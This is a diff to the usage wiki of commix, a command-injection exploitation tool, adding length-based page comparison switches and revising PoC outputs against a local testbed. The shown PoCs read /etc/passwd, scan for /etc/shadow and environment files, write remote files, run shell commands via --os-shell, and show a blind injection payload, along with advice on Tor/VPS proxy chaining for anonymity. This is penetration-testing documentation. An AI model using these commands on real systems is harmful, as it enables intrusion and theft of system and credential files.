@@ -242,6 +242,9 @@ Options:
                         condition is true.
     --code=CODE         HTTP code to match when the injected condition is
                         true.
+    --lengths           Compare pages based only on their content length.
+    --null-connection   Retrieve the boolean-based page's length without
+                        its body.
     --mine-params       Mine for hidden (unlinked) parameters to test.
     --mine-endpoints    Mine for endpoints named in the scripts a page loads.
     --jwt               Check the request's JSON Web Token and test its 'kid'.
@@ -451,6 +454,8 @@ Below is an exhaustive breakdown of all options and switches together with examp
   - [Confirm the time-based technique with a plain, uncomputed delay](#confirm-the-time-based-technique-with-a-plain-uncomputed-delay)
   - [Skip parameters with empty values during injection tests](#skip-parameters-with-empty-values-during-injection-tests)
   - [Skip parameters that do not appear to be dynamic](#skip-parameters-that-do-not-appear-to-be-dynamic)
+  - [Compare pages by their content length](#compare-pages-by-their-content-length)
+  - [Retrieve the boolean-based page's length without its body](#retrieve-the-boolean-based-pages-length-without-its-body)
   - [Compare pages by their textual content](#compare-pages-by-their-textual-content)
   - [Disable the statistical model for detecting the delay](#disable-the-statistical-model-for-detecting-the-delay)
   - [Set max number of failed attempts](#set-max-number-of-failed-attempts)
@@ -789,11 +794,7 @@ summary this run ends with is written out in full either way, since it is printe
 the line the truncation applies to:
 
 ```text
-File contents:
-root:x:0:0:root:/root:/bin/bash
-daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
-...
-mysql:x:102:106:MySQL Server,,,:/nonexistent:/bin/false
+File contents: 'root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin ... mysql:x:102:106:MySQL Server,,,:/nonexistent:/bin/false'
 ```
 
 ### Store run results to a JSON file
@@ -2804,14 +2805,10 @@ This option allows you to retrieve and read files from the target system, which 
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --file-read="/etc/passwd" 
 ```
 
-**PoC:** trimmed to the first couple of lines actually read back:
+**PoC:** the whole file comes back as one quoted line, trimmed here to its start:
 ```text
 [info] Fetching the contents of the file '/etc/passwd'.
-File contents:
-root:x:0:0:root:/root:/bin/bash
-daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
-bin:x:2:2:bin:/bin:/usr/sbin/nologin
-...
+File contents: 'root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin bin:x:2:2:bin:/bin:/usr/sbin/nologin ...'
 ```
 
 ### Write arbitrary content to a target file
@@ -2848,7 +2845,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 
 **PoC:** same mechanism as the previous example, only the destination path changes - it is `--file-dest` alone that decides where the file lands:
 ```text
-[info] The file has been successfully created in remote directory: '/tmp/remote.txt'.
+[info] The file has been successfully created in remote directory: '/tmp/local.txt'.
 ```
 
 ### Check for common files on the target
@@ -2862,8 +2859,8 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 
 **PoC:**
 ```text
-[info] Checking for 22 common files on the target.
-[info] Found 10 common files on the target:
+[info] Checking for 36 common files on the target.
+[info] Found 12 common files on the target:
 [*] '/etc/passwd'
 [*] '/etc/shadow'
 [*] '/etc/group'
@@ -2874,6 +2871,8 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 [*] '/etc/crontab'
 [*] '/etc/apache2/apache2.conf'
 [*] '/proc/self/environ'
+[*] '/.dockerenv'
+[*] '/proc/1/cgroup'
 ```
 
 ---
@@ -3719,8 +3718,7 @@ python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?
 **PoC:**
 ```text
 [info] Executing operating system command: 'uname -a'.
-Execution output:
-Linux b43589606d43 6.12.76-linuxkit #1 SMP Fri Apr 17 14:56:37 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux
+Execution output: 'Linux b43589606d43 6.12.76-linuxkit #1 SMP Fri Apr 17 14:56:37 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux'
 ```
 
 ### Prompt for an interactive command shell
@@ -3732,11 +3730,13 @@ This option opens an interactive pseudo-terminal on the target once a command in
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-shell
 ```
 
-**PoC:** once the point is confirmed, the interactive shell starts in `os_shell` mode - reading further commands from it is interactive and outside what a scripted capture can show:
+**PoC:** once the point is confirmed, the interactive shell starts in `os_shell` mode - a scripted `whoami` then `quit` through it shows the prompt and a command actually running:
 ```text
 [info] Enabling the command shell.
-Command Shell (type '?' for help)
+Command shell (type '?' for help)
 [info] Selected (default) mode: 'os_shell'.
+commix(os_shell) >
+Execution output: 'www-data'
 commix(os_shell) >
 ```
 
@@ -4414,34 +4414,30 @@ A parameter whose value never changes the page it is sent to is unlikely to reac
 > [!IMPORTANT]
 > - The verdict comes from comparing whole pages, so on a page that is mostly layout a parameter that does reach a shell can still read as static. Where that is a risk, give `--text-only` alongside, which compares the text and leaves the markup out of it.
 > - A parameter named with `-p` is tested whatever this switch concludes.
+> - The bar a parameter has to clear is read off the target itself, not a fixed number: two identical
+>   requests are compared first, and a parameter only reads as static where changing it moves the
+>   page less than that pair already did on its own. Against a target whose response is never
+>   byte-identical twice for reasons that have nothing to do with any parameter - a live `ping`'s
+>   round-trip times are the case here - that comparison still holds, rather than quietly loosening
+>   the bar to whatever the noisiest pair happened to show.
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/stateful/decoys.php?addr=127.0.0.1&fixed=anything&blank=" --skip-static --text-only
 ```
 
-**PoC (against `multiple_params.php`):** each parameter is
-probed for dynamism before being tested. On this host the comparison's own noise floor (every
-request re-runs a real `ping`, whose timing text never repeats byte for byte) now sits high enough
-that `addr`, `count` and `label` all read as static and are skipped, `count` included - which is the
-one of the three that actually reaches the shell:
-```text
-[info] Testing if GET parameter 'addr' is dynamic.
-[warning] GET parameter 'addr' does not appear to be dynamic.
-[info] Skipping static parameter 'addr'.
-[info] Testing if GET parameter 'count' is dynamic.
-[warning] GET parameter 'count' does not appear to be dynamic.
-[info] Skipping static parameter 'count'.
-[info] Testing if GET parameter 'label' is dynamic.
-[warning] GET parameter 'label' does not appear to be dynamic.
-[info] Skipping static parameter 'label'.
-[critical] All tested parameters do not appear to be injectable.
-```
+**PoC (against `multiple_params.php`, whose every response re-runs
+a real `ping`):** `addr` and `count` both read as dynamic - `count` is the one of the three that
+actually reaches the shell, and is confirmed:
 
-> [!IMPORTANT]
-> - Against a target whose response is never byte-identical twice for reasons that have nothing to
->   do with any parameter - a live `ping`'s round-trip times are the case here - this switch can
->   skip the parameter that is actually injectable. Where a scan comes back empty, try again without
->   `--skip-static` before concluding nothing is there.
+```text
+[warning] Target URL content is not stable (i.e. content differs). Page comparison is based on a sequence matcher, with the parts that move on their own left out. If no dynamic nor injectable parameter is detected, or in case of junk results, give it a go with the switch '--text-only'.
+[info] Testing if GET parameter 'addr' is dynamic.
+[info] GET parameter 'addr' appears to be dynamic.
+[warning] GET parameter 'addr' does not seem to be injectable.
+[info] Testing if GET parameter 'count' is dynamic.
+[info] GET parameter 'count' appears to be dynamic.
+[info] GET parameter 'count' appears to be injectable via results-based classic command injection technique.
+```
 
 ### Compare pages by their textual content
 Switch: `--text-only`
@@ -4450,6 +4446,37 @@ This switch compares pages by the text they show, leaving out scripts, styles, c
 
 ```bash
 python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --text-only
+```
+
+### Compare pages by their content length
+Switch: `--lengths`
+
+This switch bisects on how long the page is rather than on what it says - learned the same way the content-based comparison is, from the lengths of the two pages a known true/false question came back with during calibration. Cheaper to compare than full content, and still usable where content comparison cannot tell the two apart at all (a page masked identical either way still carries a different length).
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/blind.php?addr=127.0.0.1" --technique=b --lengths
+```
+
+**PoC:** the boolean-based technique confirmed on length alone:
+
+```text
+Identified the following injection point(s) with a total of 87 HTTP(S) requests:
+Parameter: addr (GET)
+ * Technique: Boolean-based
+ * Type: Blind command injection
+ * Payload: EQM;SHM="$(echo KJPGKM)";[ ${#SHM} -eq 6 ];
+```
+
+### Retrieve the boolean-based page's length without its body
+Switch: `--null-connection`
+
+Past a minimum page size - settled once, from the page the boolean-based calibration itself already fetched - the `Content-Length` header is read back on its own, and the body is never downloaded at all. Every probe answers on length alone this way, the same comparison `--lengths` uses, but at a fraction of the bandwidth on a large page; a response with no `Content-Length` to read (a chunked one) is answered the ordinary way instead, body and all.
+
+> [!IMPORTANT]
+> - Compression is turned off for the duration of this one request - a compressed response's `Content-Length` names the size on the wire, not the size the calibration lengths were measured on, and the two would never compare to anything meaningful.
+
+```bash
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/blind.php?addr=127.0.0.1" --technique=b --null-connection
 ```
 
 ### Disable the statistical model for detecting the delay
@@ -4880,7 +4907,7 @@ esac
 
 A single `SOCKS` proxy needs nothing but [`--proxy`](https://github.com/commixproject/commix/wiki/Usage#route-all-traffic-through-a-specified-proxy): `--proxy="socks5://127.0.0.1:1080"` puts it under every request the run makes. ProxyChains is for what that option cannot do - **chaining** several of them.
 
-ProxyChains is a powerful tool that enables transparent routing of all TCP traffic through one or more `SOCKS` proxies, such as a remote VPS `SOCKS` tunnel. It supports multi-hop `SOCKS` proxy chaining (e.g., Tor → SSH Tunnel → VPS), providing enhanced anonymity and routing flexibility. This makes it ideal for applications like commix, which do not natively support `SOCKS` proxies, allowing them to benefit from `SOCKS`-based tunneling **without requiring any internal configuration changes**.
+ProxyChains is a powerful tool that enables transparent routing of all TCP traffic through one or more `SOCKS` proxies, such as a remote VPS `SOCKS` tunnel. It supports multi-hop `SOCKS` proxy chaining (e.g., Tor → SSH Tunnel → VPS), providing enhanced anonymity and routing flexibility. That multi-hop chaining is what it adds over `--proxy` (which already talks `socks4`/`socks5` natively, one hop deep) - running commix under it needs **no internal configuration changes** on commix's side at all.
 
 To configure ProxyChains, edit its configuration file - typically located at `/etc/proxychains.conf` for system-wide settings or `~/.proxychains/proxychains.conf` for per-user configurations. Then, add your `SOCKS` proxy entry at the end of the file:
 
